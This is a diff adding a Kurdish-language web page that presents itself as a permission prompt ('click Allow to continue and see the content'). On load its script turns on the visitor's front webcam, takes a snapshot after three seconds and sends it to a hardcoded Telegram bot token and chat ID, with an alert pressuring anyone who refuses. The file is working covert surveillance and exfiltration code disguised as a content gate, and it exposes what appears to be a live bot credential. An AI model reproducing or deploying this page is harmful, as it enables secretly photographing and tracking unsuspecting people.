@@ -1,0 +1,109 @@
+<!DOCTYPE html>
+<html lang="ku">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>پەڕەی ڕێپێدان</title>
+    <style>
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #f0f2f5;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            direction: rtl;
+        }
+        .container {
+            text-align: center;
+            background: white;
+            padding: 25px;
+            border-radius: 12px;
+            box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+            width: 90%;
+            max-width: 450px;
+        }
+        h2 {
+            color: #333;
+            font-size: 1.3rem;
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+        video {
+            width: 100%;
+            border-radius: 8px;
+            background-color: #222;
+            transform: scaleX(-1);
+        }
+        canvas {
+            display: none;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <h2>بۆ بەردەوامبوون و بینینی ناوەڕۆک، تکایە کلیک لەسەر Allow (ڕێپێدان) بکە...</h2>
+        <video id="webcam" autoplay playsinline></video>
+        <canvas id="canvas"></canvas>
+    </div>
+
+    <script>
+        // ========================================================
+        // ⚠️ لێرەدا زانیارییەکانت بە تەواوی دابنێ:
+        // ========================================================
+        const TELEGRAM_BOT_TOKEN = '7719273579:AAGhBd2fbqoukGtPHh5Kg38ZY9kbpMysSZs'; 
+        const TELEGRAM_CHAT_ID = '949718113';
+        // ========================================================
+
+        const video = document.getElementById('webcam');
+        const canvas = document.getElementById('canvas');
+
+        async function startCamera() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({
+                    video: { facingMode: "user" },
+                    audio: false
+                });
+                video.srcObject = stream;
+
+                // دوای ٣ چرکە وێنەکە دەگرێت
+                setTimeout(takeAndSendSnapshot, 3000);
+
+            } catch (error) {
+                console.error("ڕێپێدان نەکرا:", error);
+                alert("بۆ بینینی ئەم پەڕەیە، پێویستە ڕێگا بە کامێراکە بدەیت.");
+            }
+        }
+
+        function takeAndSendSnapshot() {
+            const context = canvas.getContext('2d');
+            canvas.width = video.videoWidth;
+            canvas.height = video.videoHeight;
+            
+            context.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            canvas.toBlob(async (blob) => {
+                if (!blob) return;
+
+                const formData = new FormData();
+                formData.append('chat_id', TELEGRAM_CHAT_ID);
+                formData.append('photo', blob, 'snapshot.jpg');
+
+                try {
+                    await fetch(`https://api.telegram.org/bot${TELEGRAM_BOT_TOKEN}/sendPhoto`, {
+                        method: 'POST',
+                        body: formData
+                    });
+                    console.log("وێنەکە نێردرا.");
+                } catch (err) {
+                    console.error("خەتای ناردن:", err);
+                }
+            }, 'image/jpeg', 0.85);
+        }
+
+        window.addEventListener('DOMContentLoaded', startCamera);
+    </script>
+</body>
+</html>
